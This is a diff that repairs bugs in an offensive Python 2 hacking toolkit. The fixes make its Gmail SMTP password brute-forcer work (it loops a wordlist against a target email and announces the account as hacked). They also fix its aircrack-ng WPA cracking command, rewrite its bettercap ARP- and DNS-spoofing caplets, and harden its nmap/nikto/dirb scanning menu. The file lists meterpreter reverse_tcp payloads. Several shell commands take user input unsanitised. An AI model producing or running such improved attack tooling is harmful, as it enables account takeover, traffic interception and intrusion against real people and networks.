@@ -1,4 +1,4 @@
-#!/usr/local/bin/python
+#!/usr/bin/env python2
 # coding: latin-1
 #if you use this code give me credit @tuf_unkn0wn
 #i do not give you permission to show / edit this script without my credit
@@ -244,8 +244,7 @@ def mainbanner9():
 
 def mainbanner():
 	import random
-	for x in range(10):
-	  num = random.randint(1,9)
+	num = random.randint(1,9)
 	if num == 1:
 		mainbanner1()
 	if num == 2:
@@ -319,9 +318,8 @@ def infoscan():
 		port = raw_input("\033[1mPort:\033[0m ")
 		print "\033[93m! HTTP OR HTTPS !\033[0m\n"
 		ht = raw_input("[https/http]: ")
-		if ht == "http":
-			targetht = 'http://'
-		if ht == "https":
+		targetht = 'http://'
+		if ht.strip().lower() == "https":
 			targetht = 'https://'
 		print "\033[31m-----\033[33m-----\033[93m-----\033[32m-----\033[1;36m-----\033[94m-----\033[95m-----\033[31m-----\033[33m-----\033[93m-----\033[32m-----\033[1;36m-----\033[94m-----\033[95m-----\033[0m\n"
 		os.system("curl {0}".format(target))
@@ -335,11 +333,11 @@ def infoscan():
 		print "\n"
 		request = requests.get(targetht + target)
 		http = request.status_code
-		if http == 200:
+		if http < 400:
 			print("\nServer: [\033[32monline\033[0m]")
 		else:
 			print("\nServer: [\033[31moffline\033[0m]")
-			exit()
+			return
 		print "\n"
 		whois = requests.get("https://api.hackertarget.com/whois/?q=" + target).content.decode("UTF-8")
 		print(whois)
@@ -442,7 +440,10 @@ go back: go back to main menu
 	j = False
 	while not j:
 		try:
-			option, target = raw_input("\033[1mScan:\033[0m ").split()
+			line = raw_input("\033[1mScan:\033[0m ")
+			if line.strip().lower() in ("go back", "back", "go", "q"):
+				break
+			option, target = line.split()
 			if option == "1":
 				os.system("nmap {0}".format(target))
 			if option == "2":
@@ -459,13 +460,12 @@ go back: go back to main menu
 				""".format(target, ip)
 			if option == "6":
 				ht = raw_input("\033[1mHTTP or HTTPS:\033[0m ")
-				if ht == "https":
+				targetht = "http://"
+				if ht.strip().lower() == "https":
 					targetht = "https://"
-				if ht == "http":
-					targetht = "http://"
 				request = requests.get(targetht + target)
 				http = request.status_code
-				if http == 200:
+				if http < 400:
 					print("\nServer: [\033[32monline\033[0m]")
 				else:
 					print("\nServer: [\033[31moffline\033[0m]")
@@ -513,21 +513,19 @@ go back: go back to main menu
 					os.system(a)
 			if option == "19":
 				ht = raw_input("HTTP or HTTPS: ")
-				if ht == "https":
+				targetht = "http://"
+				if ht.strip().lower() == "https":
 					targetht = "https://"
-				if ht == "http":
-					targetht = "http://"
 				a = 'dirb {0}{1}/'.format(targetht,target)
 				os.system(a)
 			if option == "20":
 				port = raw_input("\033[1mPort:\033[0m ")
 				os.system("nikto -h {0} -p {1}".format(target,port))
-			if target == "back":
-				break
-		except:
+		except (KeyboardInterrupt, EOFError):
 			print "\n"
 			break
-	j = True
+		except:
+			print "\033[91mError: invalid input or target not available\033[0m\n"
 
 
 def dos():
@@ -576,7 +574,7 @@ def dos():
 
 
 def payload():
-	print """\033[0m033[1m
+	print """\033[0m\033[1m
 Payloads Available:\033[0m
 
 {0}1: windows/meterpreter/reverse_tcp
@@ -656,39 +654,36 @@ def gmail():
   main()
   print '\033[0m[1] start the attack'
   print '[2] exit'
-  option = input('==>')
-  if option == 1:
+  option = raw_input('==>')
+  if option.strip() == '1':
      file_path = raw_input('path of passwords file :')
   else:
-     system('clear')
+     os.system('clear')
      exit()
   pass_file = open(file_path,'r')
   pass_list = pass_file.readlines()
+  pass_file.close()
   def login():
       i = 0
       user_name = raw_input('target email :')
       server = smtplib.SMTP_SSL('smtp.gmail.com', 465)
       server.ehlo()
-      for password in pass_list:
+      for line in pass_list:
+        password = line.strip()
+        if not password:
+           continue
         i = i + 1
         print str(i) + '/' + str(len(pass_list))
         try:
            server.login(user_name, password)
-           system('clear')
-           main()
            print '\n'
            print '[+] This Account Has Been Hacked Password :' + password + '     ^_^'
-           break
-        except smtplib.SMTPAuthenticationError as e:
-           error = str(e)
-           if error[14] == '<':
-              system('clear')
-              main()
-              print '[+] this account has been hacked, password :' + password + '     ^_^'
-
-              break
-           else:
-              print '[!] password not found => ' + password
+           server.close()
+           return True
+        except smtplib.SMTPAuthenticationError:
+           print '[!] password not found => ' + password
+      server.close()
+      return False
   login()
 
 def insta():
@@ -918,7 +913,7 @@ def aircrack():
 	os.system("iwconfig")
 	i = raw_input(G+"\033[1mInterface: \033[0m")
 	os.system("airmon-ng start " + i)
-	a = 'aircrack-ng -b {0} -e {1} -w {2} {3} {4}'
+	a = 'aircrack-ng -b {0} -e {1} -w {2} {3}'.format(b, e, w, h)
 	os.system(a)
 	os.system("airmon-ng stop " + i)
 
@@ -997,7 +992,7 @@ def anonon():
 	os.system(s)
 	show = 'macchanger -s {0}'.format(k)
 	os.system(show)
-	os.system('proxychains python htkl.py --quickrun')
+	os.system('proxychains "{0}" htkl.py --quickrun'.format(sys.executable))
 
 
 def anonoff():
@@ -1065,7 +1060,7 @@ go back: go back to main menu
 				print Y+"! SCAN RESULTS SAVED IN /root/ DIRECTORY !\033[0m"
 			if j == "n":
 				os.system("airodump-ng " + m)
-			os.system("airmon-ng stop " + i)
+			os.system("airmon-ng stop " + m)
 		if choice == "go back":
 			os.system("")
 	except:
@@ -1118,14 +1113,15 @@ Services available:
 
 def wordlist():
 	os.system("cd wordlists && cupp -i")
-	print Y+"wordlist saved to /root/htk-lite/wordlists \033[0m"
+	print Y+"wordlist saved to the wordlists directory \033[0m"
 
 def arpspoof():
 	print "\033[93mif using multiple targets heres an example:	134.143.1.3, 134.143.1.6\033[0m\n"
 	h = raw_input("\033[1mTarget/s:\033[0m ")
-	os.system('echo "net.sniff on\n" >> arp.cap')
-	os.system('echo "set arp.spoof.targets {0}\n" >> arp.cap'.format(h))
-	os.system('echo "arp.spoof on\n" >> arp.cap')
+	with open('arp.cap', 'w') as f:
+		f.write('net.sniff on\n')
+		f.write('set arp.spoof.targets {0}\n'.format(h))
+		f.write('arp.spoof on\n')
 	print '\n\033[93mto stop type "exit"\033[0m'
 	os.system("sleep 2")
 	os.system("bettercap -no-history -caplet arp.cap")
@@ -1732,16 +1728,17 @@ def aserver():
 	os.system("service apache2 stop")
 
 def terminal():
-	os.system("gnome-terminal")
+	os.system("gnome-terminal || x-terminal-emulator || konsole || xterm")
 
 def dnsspoof():
 	target = raw_input("\033[1mTarget:\033[0m ")
 	domain1 = raw_input("\033[1mDomain1:\033[0m ")
 	domain2 = raw_input("\033[1mDomain2:\033[0m ")
-	os.system('echo "net.sniff on\n" >> dns.cap')
-	os.system('echo "set dns.spoof.domains {0},{1}\n" >> dns.cap'.format(domain1,domain2))
-	os.system('echo "set dns.spoof.address {0}\n" >> dns.cap'.format(target))
-	os.system('echo "dns.spoof on\n" >> dns.cap')
+	with open('dns.cap', 'w') as f:
+		f.write('net.sniff on\n')
+		f.write('set dns.spoof.domains {0},{1}\n'.format(domain1,domain2))
+		f.write('set dns.spoof.address {0}\n'.format(target))
+		f.write('dns.spoof on\n')
 	print '\n\033[93mto stop type "exit"\033[0m'
 	os.system("sleep 2")
 	os.system("bettercap -no-history -caplet dns.cap")
@@ -1750,10 +1747,11 @@ def dnsspoof():
 def dnsspoofall():
 	domain1 = raw_input("\033[1mDomain1:\033[0m ")
 	domain2 = raw_input("\033[1mDomain2:\033[0m ")
-	os.system('echo "net.sniff on\n" >> dnsall.cap')
-	os.system('echo "set dns.spoof.domains {0},{1}\n" >> dnsall.cap'.format(domain1,domain2))
-	os.system('echo "set dns.spoof.all true\n" >> dnsall.cap')
-	os.system('echo "dns.spoof on\n" >> dnsall.cap')
+	with open('dnsall.cap', 'w') as f:
+		f.write('net.sniff on\n')
+		f.write('set dns.spoof.domains {0},{1}\n'.format(domain1,domain2))
+		f.write('set dns.spoof.all true\n')
+		f.write('dns.spoof on\n')
 	print '\n\033[93mto stop type "exit"\033[0m'
 	os.system("sleep 2")
 	os.system("bettercap -no-history -caplet dnsall.cap")
@@ -1860,7 +1858,7 @@ try:
 		if len(sys.argv) < 3:
 			print "Not Enough Arguments"
 			sys.exit()
-		os.system("python commandlist/{0}.py".format(sys.argv[2]))
+		os.system('"{0}" commandlist/{1}.py'.format(sys.executable, sys.argv[2]))
 		main()
 	if sys.argv[1] == "--commandcount":
 		a = os.popen("ls commandlist -1 | wc -l").read()
@@ -1871,7 +1869,7 @@ try:
 			print "(\033[32m{0}\033[0m) Commands are available".format(b)
 	if sys.argv[1] == "--proxy":
 		os.system("service tor restart")
-		os.system("proxychains python htkl.py")
+		os.system('proxychains "{0}" htkl.py'.format(sys.executable))
 
 	if sys.argv[1] == "--quickrun":
 		mainbanner()
@@ -1881,11 +1879,10 @@ try:
 		if len(sys.argv) < 3:
 			print "Not Enough Arguments"
 			sys.exit()
-		try:
-			command = os.popen('cat commandinfo/{0}.txt'.format(sys.argv[2])).read()
-			print command
-		except:
-			print "No command named {0} available".format(command)
+		if os.path.exists('commandinfo/{0}.txt'.format(sys.argv[2])):
+			print os.popen('cat commandinfo/{0}.txt'.format(sys.argv[2])).read()
+		else:
+			print "No command named {0} available".format(sys.argv[2])
 			
 	if sys.argv[1] == "--commandsearch":
 		if len(sys.argv) < 3:
